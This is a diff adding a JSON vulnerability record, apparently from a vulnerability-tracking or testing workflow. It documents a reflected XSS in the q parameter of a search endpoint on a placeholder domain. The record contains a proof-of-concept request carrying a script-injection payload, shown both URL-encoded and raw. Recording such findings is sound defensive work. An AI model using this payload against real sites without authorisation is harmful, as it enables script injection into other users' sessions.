@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0003",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "搜索接口反射型 XSS",
+  "severity": "medium",
+  "target": {"scheme": "https", "host": "www.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://www.example.com/search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://www.example.com/"
+    },
+    "query": {"q": "<script>alert(1)</script>"},
+    "client_ip": "203.0.113.45"
+  },
+  "description": "q 参数直接回显未转义"
+}
